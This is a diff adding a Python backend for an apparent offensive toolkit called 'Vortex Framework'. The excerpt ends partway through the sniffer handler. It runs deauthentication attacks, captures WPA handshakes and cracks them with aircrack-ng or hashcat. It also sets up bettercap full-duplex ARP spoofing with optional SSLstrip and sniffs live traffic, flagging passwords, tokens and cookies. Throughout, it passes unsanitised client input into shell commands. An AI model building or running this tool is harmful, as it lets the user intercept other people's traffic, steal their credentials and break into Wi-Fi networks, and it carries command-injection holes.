@@ -1,0 +1,1101 @@
+#!/usr/bin/env python3
+"""
+Vortex Framework — Bettercap Independent Module Backend
+=========================================================
+Decoupled backend for two independent bettercap operations:
+
+  Module A: WiFi WPA Capture & Cracking
+    - wifi.recon via bettercap REST API or CLI
+    - Handshake capture monitoring
+    - Cracking worker (aircrack-ng / hashcat subprocess)
+
+  Module B: ARP Full-Duplex Spoof & Live Sniffer
+    - ARP spoof controls (targets, full-duplex toggle)
+    - TShark-powered real-time packet stream via WebSocket
+    - Protocol stats, credential detection, packet detail inspector
+
+Each module has its own process pool so operations don't interfere.
+"""
+
+import os
+import re
+import json
+import time
+import signal
+import subprocess
+import threading
+import shutil
+from pathlib import Path
+from datetime import datetime
+
+from flask_socketio import SocketIO, emit
+
+# ---------------------------------------------------------------------------
+# Paths
+# ---------------------------------------------------------------------------
+BASE_DIR = Path(__file__).resolve().parent.parent
+WORKSPACE_DIR = BASE_DIR / "workspace"
+LOGS_DIR = WORKSPACE_DIR / "logs"
+HS_DIR = WORKSPACE_DIR / "handshakes"
+CAPTURES_DIR = WORKSPACE_DIR / "captures"
+
+STRIP_ANSI = re.compile(r'\x1B\[[0-9;]*[mKHJG]')
+
+# ---------------------------------------------------------------------------
+# Credential detection keywords
+# ---------------------------------------------------------------------------
+SENSITIVE_KEYWORDS = [
+    "password", "passwd", "pwd", "auth", "login", "user", "username",
+    "token", "bearer", "authorization:", "pass=", "pwd=", "api_key", "secret",
+    "cookie", "session", "credential"
+]
+
+
+def clean(text):
+    return STRIP_ANSI.sub('', text)
+
+
+# ==========================================================================
+# Module State — independent from the main pipeline
+# ==========================================================================
+bettercap_state = {
+    # --- WiFi Module ---
+    "wifi": {
+        "running": False,
+        "recon_active": False,
+        "interface": None,
+        "access_points": [],
+        "handshakes": [],
+        "capture_status": "idle",  # idle | listening | captured
+        "crack_status": "idle",    # idle | running | found | exhausted
+        "crack_result": None,
+        "process": None,           # bettercap wifi process
+        "crack_process": None,     # aircrack/hashcat process
+    },
+    # --- ARP / Sniffer Module ---
+    "arp": {
+        "running": False,
+        "interface": None,
+        "fullduplex": True,
+        "targets": "",             # comma-separated target IPs
+        "gateway": "",
+        "spoof_active": False,
+        "sniffer_active": False,
+        "process": None,           # bettercap ARP process
+        "tshark_process": None,    # tshark live stream process
+        "packet_count": 0,
+        "proto_stats": {
+            "DNS": 0, "HTTP": 0, "TLS": 0, "ARP": 0,
+            "TCP": 0, "UDP": 0, "ICMP": 0, "DHCP": 0, "OTHER": 0
+        },
+        "credentials": [],
+        "hosts": [],               # discovered network hosts
+    },
+}
+
+
+def _kill_proc(proc):
+    """Safely terminate a subprocess."""
+    if proc and proc.poll() is None:
+        try:
+            proc.terminate()
+            proc.wait(timeout=3)
+        except Exception:
+            try:
+                proc.kill()
+            except Exception:
+                pass
+
+
+def _stream_to_socket(proc, event_name, socketio, extra=None):
+    """Read subprocess stdout line-by-line and emit via socketio."""
+    try:
+        for line in iter(proc.stdout.readline, ''):
+            if not line:
+                break
+            payload = {
+                "line": line.rstrip('\n'),
+                "clean": clean(line.rstrip('\n')),
+                "timestamp": datetime.now().strftime("%H:%M:%S.%f")[:-3],
+            }
+            if extra:
+                payload.update(extra)
+            socketio.emit(event_name, payload)
+        proc.wait()
+        socketio.emit(event_name + "_complete", {
+            "exit_code": proc.returncode,
+        })
+    except Exception as e:
+        socketio.emit(event_name, {
+            "line": f"[error] {e}",
+            "clean": f"[error] {e}",
+            "timestamp": datetime.now().strftime("%H:%M:%S"),
+        })
+
+
+def _emit_error(socketio, module, message, detail=""):
+    """Emit a structured error toast and log to module terminal."""
+    socketio.emit("bc_error", {
+        "module": module,
+        "message": message,
+        "detail": str(detail) if detail else "",
+        "timestamp": datetime.now().strftime("%H:%M:%S"),
+    })
+    socketio.emit("bc_terminal", {
+        "module": module,
+        "line": f"[-] ERROR: {message}" + (f" — {detail}" if detail else ""),
+        "clean": f"[-] ERROR: {message}" + (f" — {detail}" if detail else ""),
+    })
+
+
+def _emit_success(socketio, module, message):
+    """Emit a structured success toast and log to module terminal."""
+    socketio.emit("bc_success", {
+        "module": module,
+        "message": message,
+        "timestamp": datetime.now().strftime("%H:%M:%S"),
+    })
+    socketio.emit("bc_terminal", {
+        "module": module,
+        "line": f"[+] {message}",
+        "clean": f"[+] {message}",
+    })
+
+
+# ==========================================================================
+# Register all socket events for the bettercap modules
+# ==========================================================================
+def register_bettercap_events(socketio: SocketIO):
+    """Attach all bettercap module socket handlers."""
+
+    # ------------------------------------------------------------------
+    # Shared: System Capability & Tool Health Check
+    # ------------------------------------------------------------------
+    @socketio.on("bc_check_system")
+    def bc_check_system():
+        """Audit required CLI tools on the host system."""
+        tools = {
+            "bettercap": bool(shutil.which("bettercap")),
+            "tshark": bool(shutil.which("tshark")),
+            "aircrack_ng": bool(shutil.which("aircrack-ng")),
+            "hashcat": bool(shutil.which("hashcat")),
+            "hcxpcapngtool": bool(shutil.which("hcxpcapngtool")),
+            "arp_scan": bool(shutil.which("arp-scan")),
+            "nmcli": bool(shutil.which("nmcli")),
+            "iw": bool(shutil.which("iw")),
+        }
+        has_root = os.geteuid() == 0
+        can_sudo = False
+        if has_root:
+            can_sudo = True
+        else:
+            try:
+                res = subprocess.run("sudo -n true 2>/dev/null", shell=True, timeout=2)
+                can_sudo = (res.returncode == 0)
+            except Exception:
+                can_sudo = False
+
+        emit("bc_system_status", {
+            "tools": tools,
+            "is_root": has_root,
+            "can_sudo": can_sudo,
+            "timestamp": datetime.now().strftime("%H:%M:%S"),
+        })
+
+    # ------------------------------------------------------------------
+    # Shared: Get module state
+    # ------------------------------------------------------------------
+    @socketio.on("bc_get_state")
+    def bc_get_state():
+        safe_wifi = {k: v for k, v in bettercap_state["wifi"].items()
+                     if k not in ("process", "crack_process")}
+        safe_arp = {k: v for k, v in bettercap_state["arp"].items()
+                    if k not in ("process", "tshark_process")}
+        emit("bc_state_update", {"wifi": safe_wifi, "arp": safe_arp})
+
+    # ------------------------------------------------------------------
+    # Shared: Detect available interfaces for the bettercap modules
+    # ------------------------------------------------------------------
+    @socketio.on("bc_detect_interfaces")
+    def bc_detect_interfaces():
+        interfaces = []
+        try:
+            # Get all network interfaces
+            result = subprocess.run(
+                "ip -o link show | awk -F': ' '{print $2}'",
+                shell=True, capture_output=True, text=True, timeout=5
+            )
+            all_ifaces = [i.strip().split('@')[0] for i in result.stdout.strip().split('\n') if i.strip()]
+
+            for iface in all_ifaces:
+                if iface == "lo":
+                    continue
+                iface_type = "ethernet"
+                # Check if wireless
+                wireless_check = subprocess.run(
+                    f"iw dev {iface} info 2>/dev/null",
+                    shell=True, capture_output=True, text=True, timeout=3
+                )
+                if wireless_check.returncode == 0:
+                    iface_type = "wireless"
+
+                # Get IP if assigned
+                ip_check = subprocess.run(
+                    f"ip -4 addr show dev {iface} 2>/dev/null | awk '/inet /{{print $2}}' | cut -d/ -f1",
+                    shell=True, capture_output=True, text=True, timeout=3
+                )
+                ip_addr = ip_check.stdout.strip() or None
+
+                # Get MAC
+                mac_check = subprocess.run(
+                    f"cat /sys/class/net/{iface}/address 2>/dev/null",
+                    shell=True, capture_output=True, text=True, timeout=3
+                )
+                mac_addr = mac_check.stdout.strip() or None
+
+                interfaces.append({
+                    "name": iface,
+                    "type": iface_type,
+                    "ip": ip_addr,
+                    "mac": mac_addr,
+                })
+        except Exception as e:
+            emit("bc_terminal", {
+                "module": "system",
+                "line": f"[-] Interface detection error: {e}",
+                "clean": f"[-] Interface detection error: {e}",
+            })
+
+        emit("bc_interfaces", {"interfaces": interfaces})
+
+    # ------------------------------------------------------------------
+    # Shared: Discover gateway
+    # ------------------------------------------------------------------
+    @socketio.on("bc_detect_gateway")
+    def bc_detect_gateway():
+        try:
+            gw_result = subprocess.run(
+                "ip route | awk '/default/ {print $3}' | head -1",
+                shell=True, capture_output=True, text=True, timeout=5
+            )
+            gateway = gw_result.stdout.strip()
+            emit("bc_gateway_detected", {"gateway": gateway})
+        except Exception:
+            emit("bc_gateway_detected", {"gateway": ""})
+
+    # ------------------------------------------------------------------
+    # Shared: Discover hosts on the network
+    # ------------------------------------------------------------------
+    @socketio.on("bc_discover_hosts")
+    def bc_discover_hosts(data):
+        iface = data.get("interface", "")
+        if not iface:
+            _emit_error(socketio, "arp", "No interface selected", "Please select a network interface before discovering hosts.")
+            emit("bc_hosts_discovered", {"hosts": []})
+            return
+
+        emit("bc_terminal", {
+            "module": "arp",
+            "line": f"[*] Discovering hosts on {iface}...",
+            "clean": f"[*] Discovering hosts on {iface}...",
+        })
+
+        hosts = []
+        try:
+            # Use arp-scan or nmap for host discovery
+            if shutil.which("arp-scan"):
+                result = subprocess.run(
+                    f"sudo arp-scan -I {iface} --localnet 2>/dev/null",
+                    shell=True, capture_output=True, text=True, timeout=15
+                )
+                for line in result.stdout.strip().split('\n'):
+                    parts = line.split('\t')
+                    if len(parts) >= 3 and re.match(r'\d+\.\d+\.\d+\.\d+', parts[0].strip()):
+                        hosts.append({
+                            "ip": parts[0].strip(),
+                            "mac": parts[1].strip(),
+                            "vendor": parts[2].strip() if len(parts) > 2 else "Unknown",
+                        })
+            else:
+                # Fallback: ip neigh + ping sweep
+                result = subprocess.run(
+                    "ip neigh show | awk '{print $1, $5, $6}'",
+                    shell=True, capture_output=True, text=True, timeout=10
+                )
+                for line in result.stdout.strip().split('\n'):
+                    parts = line.split()
+                    if len(parts) >= 2 and re.match(r'\d+\.\d+\.\d+\.\d+', parts[0]):
+                        hosts.append({
+                            "ip": parts[0],
+                            "mac": parts[1] if len(parts) > 1 else "Unknown",
+                            "vendor": "Unknown",
+                        })
+        except Exception as e:
+            emit("bc_terminal", {
+                "module": "arp",
+                "line": f"[-] Host discovery error: {e}",
+                "clean": f"[-] Host discovery error: {e}",
+            })
+
+        bettercap_state["arp"]["hosts"] = hosts
+        emit("bc_hosts_discovered", {"hosts": hosts})
+        emit("bc_terminal", {
+            "module": "arp",
+            "line": f"[+] Found {len(hosts)} host(s) on the network",
+            "clean": f"[+] Found {len(hosts)} host(s) on the network",
+        })
+
+    # ===================================================================
+    # MODULE A: WiFi WPA Capture & Cracking
+    # ===================================================================
+
+    @socketio.on("bc_wifi_scan")
+    def bc_wifi_scan(data):
+        """Scan for WiFi access points using iw / nmcli."""
+        iface = data.get("interface", "")
+        if not iface:
+            _emit_error(socketio, "wifi", "No interface selected", "Please select a wireless network interface before scanning.")
+            emit("bc_wifi_aps", {"access_points": []})
+            return
+
+        bettercap_state["wifi"]["interface"] = iface
+        bettercap_state["wifi"]["recon_active"] = True
+
+        emit("bc_terminal", {
+            "module": "wifi",
+            "line": f"[*] Scanning for access points on {iface}...",
+            "clean": f"[*] Scanning for access points on {iface}...",
+        })
+
+        aps = []
+        try:
+            subprocess.run(
+                f"nmcli dev wifi rescan ifname {iface} 2>/dev/null",
+                shell=True, capture_output=True, timeout=8
+            )
+            time.sleep(2)
+            result = subprocess.run(
+                f"nmcli -t -f SSID,BSSID,CHAN,SIGNAL,SECURITY dev wifi list ifname {iface}",
+                shell=True, capture_output=True, text=True, timeout=10
+            )
+            for line in result.stdout.strip().split('\n'):
+                if not line:
+                    continue
+                # Parse nmcli -t output (colon-delimited, but BSSID has colons)
+                mac_match = re.search(r'([0-9A-Fa-f]{2}\\?:){5}[0-9A-Fa-f]{2}', line)
+                if mac_match:
+                    raw_bssid = mac_match.group(0)
+                    bssid = raw_bssid.replace('\\', '')
+                    idx = line.index(raw_bssid)
+                    ssid = line[:idx].rstrip(':').replace('\\:', ':') or "<hidden>"
+                    rest = line[idx + len(raw_bssid):].lstrip(':')
+                    rest_parts = rest.split(':')
+                    aps.append({
+                        "ssid": ssid,
+                        "bssid": bssid,
+                        "channel": rest_parts[0] if len(rest_parts) > 0 else "?",
+                        "signal": rest_parts[1] if len(rest_parts) > 1 else "?",
+                        "security": ':'.join(rest_parts[2:]) if len(rest_parts) > 2 else "OPN",
+                        "clients": 0,
+                    })
+                else:
+                    parts = line.split(':')
+                    if len(parts) >= 5:
+                        aps.append({
+                            "ssid": parts[0] or "<hidden>",
+                            "bssid": ':'.join(parts[1:7]),
+                            "channel": parts[7] if len(parts) > 7 else "?",
+                            "signal": parts[8] if len(parts) > 8 else "?",
+                            "security": ':'.join(parts[9:]) if len(parts) > 9 else "OPN",
+                            "clients": 0,
+                        })
+        except Exception as e:
+            emit("bc_terminal", {
+                "module": "wifi",
+                "line": f"[-] WiFi scan error: {e}",
+                "clean": f"[-] WiFi scan error: {e}",
+            })
+
+        bettercap_state["wifi"]["access_points"] = aps
+        bettercap_state["wifi"]["recon_active"] = False
+        emit("bc_wifi_aps", {"access_points": aps})
+        emit("bc_terminal", {
+            "module": "wifi",
+            "line": f"[+] Found {len(aps)} access point(s)",
+            "clean": f"[+] Found {len(aps)} access point(s)",
+        })
+
+    @socketio.on("bc_wifi_capture")
+    def bc_wifi_capture(data):
+        """Start WPA handshake capture for a target BSSID."""
+        iface = data.get("interface", "")
+        bssid = data.get("bssid", "")
+        channel = data.get("channel", "")
+        ssid = data.get("ssid", "")
+        deauth = data.get("deauth", True)
+
+        if not iface or not bssid:
+            _emit_error(socketio, "wifi", "Target selection required", "Please select a target access point with valid BSSID and interface.")
+            emit("bc_wifi_capture_status", {"status": "idle"})
+            return
+
+        if not shutil.which("airodump-ng") or not shutil.which("airmon-ng"):
+            _emit_error(socketio, "wifi", "aircrack-ng suite missing", "airodump-ng / airmon-ng is required for handshake capture. Install: sudo apt install aircrack-ng")
+            emit("bc_wifi_capture_status", {"status": "idle"})
+            return
+
+        _kill_proc(bettercap_state["wifi"]["process"])
+
+        bettercap_state["wifi"]["running"] = True
+        bettercap_state["wifi"]["capture_status"] = "listening"
+        bettercap_state["wifi"]["interface"] = iface
+
+        os.makedirs(str(HS_DIR), exist_ok=True)
+        os.makedirs(str(CAPTURES_DIR), exist_ok=True)
+
+        emit("bc_wifi_capture_status", {"status": "listening", "bssid": bssid, "ssid": ssid})
+
+        # Build capture command — use airodump-ng for handshake capture
+        capture_file = str(CAPTURES_DIR / f"capture_{bssid.replace(':', '')}")
+        cmd = (
+            f"sudo bash -c '"
+            f"airmon-ng check kill 2>/dev/null; "
+            f"sleep 1; "
+            f"airmon-ng start {iface} 2>&1; "
+            f"MON_IF=$(iw dev 2>/dev/null | awk \"\\$1==\\\"Interface\\\" && \\$2~/mon/{{print \\$2}}\" | head -1); "
+            f"if [ -z \"$MON_IF\" ]; then MON_IF=\"{iface}mon\"; fi; "
+            f"echo \"MONITOR_IFACE=$MON_IF\"; "
+        )
+
+        if deauth:
+            # Run deauth in background, then capture
+            cmd += (
+                f"timeout 60 aireplay-ng --deauth 5 -a {bssid} $MON_IF 2>&1 & "
+                f"DEAUTH_PID=$!; "
+            )
+
+        cmd += (
+            f"timeout 120 airodump-ng --bssid {bssid} "
+            f"{f'--channel {channel}' if channel else ''} "
+            f"--write {capture_file} --output-format pcap $MON_IF 2>&1; "
+            f"echo \"CAPTURE_COMPLETE\"; "
+            f"'"
+        )
+
+        proc = subprocess.Popen(
+            cmd, shell=True,
+            stdout=subprocess.PIPE,
+            stderr=subprocess.STDOUT,
+            stdin=subprocess.PIPE,
+            text=True,
+            bufsize=1,
+        )
+        bettercap_state["wifi"]["process"] = proc
+
+        def monitor_capture():
+            handshake_found = False
+            try:
+                for line in iter(proc.stdout.readline, ''):
+                    if not line:
+                        break
+                    cleaned = clean(line.rstrip('\n'))
+                    socketio.emit("bc_terminal", {
+                        "module": "wifi",
+                        "line": cleaned,
+                        "clean": cleaned,
+                    })
+                    # Check for handshake capture indicators
+                    if "WPA handshake" in cleaned or "PMKID" in cleaned:
+                        handshake_found = True
+                        bettercap_state["wifi"]["capture_status"] = "captured"
+                        hs_entry = {
+                            "bssid": bssid,
+                            "ssid": ssid,
+                            "file": capture_file + "-01.cap",
+                            "time": datetime.now().strftime("%H:%M:%S"),
+                            "type": "PMKID" if "PMKID" in cleaned else "4-Way",
+                        }
+                        bettercap_state["wifi"]["handshakes"].append(hs_entry)
+                        socketio.emit("bc_wifi_handshake_captured", hs_entry)
+                proc.wait()
+            except Exception:
+                pass
+
+            bettercap_state["wifi"]["running"] = False
+            if not handshake_found:
+                bettercap_state["wifi"]["capture_status"] = "idle"
+            socketio.emit("bc_wifi_capture_status", {
+                "status": bettercap_state["wifi"]["capture_status"],
+                "bssid": bssid,
+                "ssid": ssid,
+            })
+
+        threading.Thread(target=monitor_capture, daemon=True).start()
+
+    @socketio.on("bc_wifi_stop_capture")
+    def bc_wifi_stop_capture():
+        """Stop any active WiFi capture."""
+        _kill_proc(bettercap_state["wifi"]["process"])
+        bettercap_state["wifi"]["running"] = False
+        # Restore interface
+        iface = bettercap_state["wifi"].get("interface", "")
+        if iface:
+            subprocess.run(
+                f"sudo bash -c 'airmon-ng stop {iface}mon 2>/dev/null; "
+                f"systemctl restart NetworkManager 2>/dev/null'",
+                shell=True, capture_output=True
+            )
+        emit("bc_terminal", {
+            "module": "wifi",
+            "line": "[+] WiFi capture stopped, interface restored",
+            "clean": "[+] WiFi capture stopped, interface restored",
+        })
+
+    @socketio.on("bc_wifi_crack")
+    def bc_wifi_crack(data):
+        """Start cracking a captured handshake."""
+        capture_file = data.get("file", "").strip()
+        wordlist = data.get("wordlist", "/usr/share/wordlists/rockyou.txt").strip()
+        bssid = data.get("bssid", "").strip()
+        method = data.get("method", "aircrack").lower()  # aircrack or hashcat
+
+        if not capture_file:
+            _emit_error(socketio, "wifi", "No capture file selected", "Please choose a valid .cap or .pcap file.")
+            bettercap_state["wifi"]["crack_status"] = "idle"
+            emit("bc_wifi_crack_status", {"status": "idle", "method": method})
+            return
+
+        if not os.path.exists(capture_file):
+            _emit_error(socketio, "wifi", "Capture file does not exist", capture_file)
+            bettercap_state["wifi"]["crack_status"] = "idle"
+            emit("bc_wifi_crack_status", {"status": "idle", "method": method})
+            return
+
+        if not wordlist:
+            _emit_error(socketio, "wifi", "No wordlist specified", "Please specify a wordlist path.")
+            bettercap_state["wifi"]["crack_status"] = "idle"
+            emit("bc_wifi_crack_status", {"status": "idle", "method": method})
+            return
+
+        if not os.path.exists(wordlist):
+            _emit_error(socketio, "wifi", "Wordlist file not found", f"The file '{wordlist}' does not exist on disk.")
+            bettercap_state["wifi"]["crack_status"] = "idle"
+            emit("bc_wifi_crack_status", {"status": "idle", "method": method})
+            return
+
+        _kill_proc(bettercap_state["wifi"]["crack_process"])
+        bettercap_state["wifi"]["crack_status"] = "running"
+        bettercap_state["wifi"]["crack_result"] = None
+
+        emit("bc_wifi_crack_status", {"status": "running", "method": method})
+        emit("bc_terminal", {
+            "module": "wifi",
+            "line": f"[*] Initializing {method.upper()} cracking against {bssid or 'all BSSIDs'}...",
+            "clean": f"[*] Initializing {method.upper()} cracking against {bssid or 'all BSSIDs'}...",
+        })
+
+        if method == "hashcat":
+            if not shutil.which("hashcat"):
+                _emit_error(socketio, "wifi", "Hashcat not found", "Hashcat binary is not installed on this system. Falling back to aircrack-ng.")
+                method = "aircrack"
+            else:
+                hcxpcap = shutil.which("hcxpcapngtool")
+                if hcxpcap:
+                    out_22000 = capture_file.rsplit('.', 1)[0] + ".hc22000"
+                    emit("bc_terminal", {
+                        "module": "wifi",
+                        "line": f"[*] Converting capture to Hashcat 22000 format via hcxpcapngtool...",
+                        "clean": f"[*] Converting capture to Hashcat 22000 format via hcxpcapngtool...",
+                    })
+                    subprocess.run(f"{hcxpcap} -o '{out_22000}' '{capture_file}' 2>&1", shell=True, capture_output=True, timeout=15)
+                    if os.path.exists(out_22000) and os.path.getsize(out_22000) > 0:
+                        cmd = f"hashcat -m 22000 '{out_22000}' '{wordlist}' --force --status --status-timer=3 2>&1"
+                    else:
+                        emit("bc_terminal", {
+                            "module": "wifi",
+                            "line": "[-] hcxpcapngtool found no PMKID/EAPOL hashes in capture. Falling back to aircrack-ng...",
+                            "clean": "[-] hcxpcapngtool found no PMKID/EAPOL hashes in capture. Falling back to aircrack-ng...",
+                        })
+                        method = "aircrack"
+                else:
+                    emit("bc_terminal", {
+                        "module": "wifi",
+                        "line": "[-] hcxpcapngtool not found. Falling back to aircrack-ng...",
+                        "clean": "[-] hcxpcapngtool not found. Falling back to aircrack-ng...",
+                    })
+                    method = "aircrack"
+
+        if method == "aircrack":
+            if not shutil.which("aircrack-ng"):
+                _emit_error(socketio, "wifi", "aircrack-ng not found", "Please install aircrack-ng: sudo apt install aircrack-ng")
+                bettercap_state["wifi"]["crack_status"] = "idle"
+                emit("bc_wifi_crack_status", {"status": "idle", "method": "aircrack"})
+                return
+            bssid_flag = f"-b '{bssid}'" if bssid else ""
+            cmd = f"aircrack-ng -w '{wordlist}' {bssid_flag} '{capture_file}' 2>&1"
+
+        try:
+            proc = subprocess.Popen(
+                cmd, shell=True,
+                stdout=subprocess.PIPE,
+                stderr=subprocess.STDOUT,
+                text=True,
+                bufsize=1,
+            )
+            bettercap_state["wifi"]["crack_process"] = proc
+        except Exception as e:
+            _emit_error(socketio, "wifi", f"Failed to spawn cracking engine: {e}")
+            bettercap_state["wifi"]["crack_status"] = "idle"
+            emit("bc_wifi_crack_status", {"status": "idle", "method": method})
+            return
+
+        def monitor_crack():
+            password_found = None
+            try:
+                for line in iter(proc.stdout.readline, ''):
+                    if not line:
+                        break
+                    cleaned = clean(line.rstrip('\n'))
+                    socketio.emit("bc_terminal", {
+                        "module": "wifi",
+                        "line": cleaned,
+                        "clean": cleaned,
+                    })
+                    socketio.emit("bc_wifi_crack_output", {"line": cleaned})
+                    # Detect found password
+                    if "KEY FOUND!" in cleaned:
+                        match = re.search(r'\[\s*(.*?)\s*\]', cleaned)
+                        if match:
+                            password_found = match.group(1)
+                    elif "Cracked" in cleaned or "cracked" in cleaned:
+                        parts = cleaned.split(':')
+                        if len(parts) >= 2:
+                            password_found = parts[-1].strip()
+                proc.wait()
+            except Exception:
+                pass
+
+            if password_found:
+                bettercap_state["wifi"]["crack_status"] = "found"
+                bettercap_state["wifi"]["crack_result"] = password_found
+                socketio.emit("bc_wifi_crack_result", {
+                    "status": "found",
+                    "password": password_found,
+                    "bssid": bssid,
+                })
+            else:
+                bettercap_state["wifi"]["crack_status"] = "exhausted"
+                socketio.emit("bc_wifi_crack_result", {
+                    "status": "exhausted",
+                    "password": None,
+                    "bssid": bssid,
+                })
+            socketio.emit("bc_wifi_crack_status", {
+                "status": bettercap_state["wifi"]["crack_status"],
+                "method": method,
+            })
+
+        threading.Thread(target=monitor_crack, daemon=True).start()
+
+    @socketio.on("bc_wifi_stop_crack")
+    def bc_wifi_stop_crack():
+        _kill_proc(bettercap_state["wifi"]["crack_process"])
+        bettercap_state["wifi"]["crack_status"] = "idle"
+        emit("bc_wifi_crack_status", {"status": "idle", "method": ""})
+
+    @socketio.on("bc_wifi_list_handshakes")
+    def bc_wifi_list_handshakes():
+        """List all captured handshake files in the workspace."""
+        hs_files = []
+        for d in [HS_DIR, CAPTURES_DIR]:
+            if d.exists():
+                for f in d.glob("*.cap"):
+                    hs_files.append({
+                        "file": str(f),
+                        "name": f.name,
+                        "size": f.stat().st_size,
+                        "modified": datetime.fromtimestamp(f.stat().st_mtime).strftime("%Y-%m-%d %H:%M"),
+                    })
+                for f in d.glob("*.pcap"):
+                    hs_files.append({
+                        "file": str(f),
+                        "name": f.name,
+                        "size": f.stat().st_size,
+                        "modified": datetime.fromtimestamp(f.stat().st_mtime).strftime("%Y-%m-%d %H:%M"),
+                    })
+        # Include any from state
+        emit("bc_wifi_handshake_list", {"files": hs_files})
+
+    # ===================================================================
+    # MODULE B: ARP Full-Duplex Spoof & Live Sniffer
+    # ===================================================================
+
+    @socketio.on("bc_arp_start")
+    def bc_arp_start(data):
+        """Start ARP spoofing via bettercap with full-duplex support."""
+        iface = data.get("interface", "")
+        targets = data.get("targets", "")
+        fullduplex = data.get("fullduplex", True)
+        gateway = data.get("gateway", "")
+        sslstrip = data.get("sslstrip", False)
+
+        if not iface:
+            _emit_error(socketio, "arp", "Interface required", "Please select a network interface before starting ARP spoof.")
+            return
+
+        if not shutil.which("bettercap"):
+            _emit_error(socketio, "arp", "Bettercap not found", "The bettercap binary is not installed on this system.")
+            emit("bc_arp_status", {"running": False, "spoof_active": False})
+            return
+
+        # Enable IPv4 forwarding automatically if possible
+        try:
+            subprocess.run("sudo -n sysctl -w net.ipv4.ip_forward=1 >/dev/null 2>&1", shell=True, timeout=2)
+        except Exception:
+            pass
+
+        _kill_proc(bettercap_state["arp"]["process"])
+
+        bettercap_state["arp"]["interface"] = iface
+        bettercap_state["arp"]["targets"] = targets
+        bettercap_state["arp"]["fullduplex"] = fullduplex
+        bettercap_state["arp"]["gateway"] = gateway
+
+        os.makedirs(str(LOGS_DIR), exist_ok=True)
+
+        # Build caplet
+        caplet_lines = [
+            "events.ignore net.probe",
+            "events.ignore endpoint.lost",
+            "events.ignore endpoint.new",
+            "net.probe on",
+            f"set net.sniff.output {LOGS_DIR}/vortex_arp_capture.pcap",
+            "set net.sniff.verbose false",
+            "net.sniff on",
+            f"set arp.spoof.fullduplex {'true' if fullduplex else 'false'}",
+            "set arp.spoof.internal true",
+        ]
+
+        if targets:
+            caplet_lines.append(f"set arp.spoof.targets {targets}")
+
+        caplet_lines.append("arp.spoof on")
+
+        if sslstrip:
+            caplet_lines.extend([
+                "set http.proxy.sslstrip true",
+                "http.proxy on",
+            ])
+
+        caplet_path = "/tmp/vortex_arp_module.cap"
+        with open(caplet_path, 'w') as f:
+            f.write('\n'.join(caplet_lines) + '\n')
+
+        sudo_pfx = "sudo -n " if os.geteuid() != 0 else ""
+        cmd = f"{sudo_pfx}bettercap -iface {iface} -caplet {caplet_path} -silent 2>&1"
+
+        emit("bc_terminal", {
+            "module": "arp",
+            "line": f"[*] Starting ARP spoof on {iface} (Full-Duplex: {fullduplex}, Targets: {targets or 'subnet'})",
+            "clean": f"[*] Starting ARP spoof on {iface} (Full-Duplex: {fullduplex}, Targets: {targets or 'subnet'})",
+        })
+
+        try:
+            proc = subprocess.Popen(
+                cmd, shell=True,
+                stdout=subprocess.PIPE,
+                stderr=subprocess.STDOUT,
+                stdin=subprocess.PIPE,
+                text=True,
+                bufsize=1,
+            )
+            bettercap_state["arp"]["process"] = proc
+            bettercap_state["arp"]["running"] = True
+            bettercap_state["arp"]["spoof_active"] = True
+
+            emit("bc_arp_status", {
+                "running": True,
+                "spoof_active": True,
+                "fullduplex": fullduplex,
+                "targets": targets,
+            })
+        except Exception as e:
+            _emit_error(socketio, "arp", f"Failed to start bettercap: {e}")
+            bettercap_state["arp"]["running"] = False
+            bettercap_state["arp"]["spoof_active"] = False
+            emit("bc_arp_status", {"running": False, "spoof_active": False})
+            return
+
+        def monitor_arp():
+            try:
+                for line in iter(proc.stdout.readline, ''):
+                    if not line:
+                        break
+                    cleaned = clean(line.rstrip('\n'))
+                    socketio.emit("bc_terminal", {
+                        "module": "arp",
+                        "line": cleaned,
+                        "clean": cleaned,
+                    })
+                proc.wait()
+            except Exception:
+                pass
+            bettercap_state["arp"]["running"] = False
+            bettercap_state["arp"]["spoof_active"] = False
+            socketio.emit("bc_arp_status", {
+                "running": False,
+                "spoof_active": False,
+            })
+
+        threading.Thread(target=monitor_arp, daemon=True).start()
+
+    @socketio.on("bc_arp_stop")
+    def bc_arp_stop():
+        """Stop ARP spoofing and restore ARP tables."""
+        _kill_proc(bettercap_state["arp"]["process"])
+        bettercap_state["arp"]["running"] = False
+        bettercap_state["arp"]["spoof_active"] = False
+
+        # Restore ARP by flushing
+        iface = bettercap_state["arp"].get("interface", "")
+        if iface:
+            subprocess.run(
+                f"sudo ip neigh flush dev {iface} 2>/dev/null",
+                shell=True, capture_output=True
+            )
+
+        emit("bc_arp_status", {"running": False, "spoof_active": False})
+        emit("bc_terminal", {
+            "module": "arp",
+            "line": "[+] ARP spoof stopped, ARP tables restored",
+            "clean": "[+] ARP spoof stopped, ARP tables restored",
+        })
+
+    # --- Live Sniffer (TShark-powered packet stream) ---
+
+    @socketio.on("bc_sniffer_start")
+    def bc_sniffer_start(data):
+        """Start live packet sniffing via tshark, streaming packets to the UI."""
+        iface = data.get("interface", "")
+        bpf_filter = data.get("filter", "")
+
+        if not iface:
+            _emit_error(socketio, "arp", "Interface required", "Please select a network interface before starting the sniffer.")
+            emit("bc_sniffer_status", {"active": False})
+            return
+
+        _kill_proc(bettercap_state["arp"]["tshark_process"])
+
+        tshark_bin = shutil.which("tshark")
+        if not tshark_bin:
+            _emit_error(socketio, "arp", "TShark not found", "Install via: sudo apt install tshark")
+            emit("bc_sniffer_status", {"active": False})
+            return
+
+        bettercap_state["arp"]["interface"] = iface
+        bettercap_state["arp"]["sniffer_active"] = True
+        bettercap_state["arp"]["packet_count"] = 0
+        bettercap_state["arp"]["proto_stats"] = {
+            "DNS": 0, "HTTP": 0, "TLS": 0, "ARP": 0,
+            "TCP": 0, "UDP": 0, "ICMP": 0, "DHCP": 0, "OTHER": 0
+        }
+        bettercap_state["arp"]["credentials"] = []
+
+        cmd = [
+            tshark_bin,
+            "-l",               # Line-buffered
+            "-t", "r",          # Relative timestamps
+            "-T", "fields",
+            "-e", "frame.number",
+            "-e", "_ws.col.Time",
+            "-e", "_ws.col.Source",
+            "-e", "_ws.col.Destination",
+            "-e", "_ws.col.Protocol",
+            "-e", "frame.len",
+            "-e", "_ws.col.Info",
+            "-i", iface,
+        ]
+
+        if bpf_filter:
+            cmd.extend(["-f", bpf_filter])
+
+        emit("bc_terminal", {
+            "module": "arp",
+            "line": f"[*] Starting live packet sniffer on {iface}" + (f" (BPF filter: {bpf_filter})" if bpf_filter else "") + "...",
+            "clean": f"[*] Starting live packet sniffer on {iface}" + (f" (BPF filter: {bpf_filter})" if bpf_filter else "") + "...",
+        })
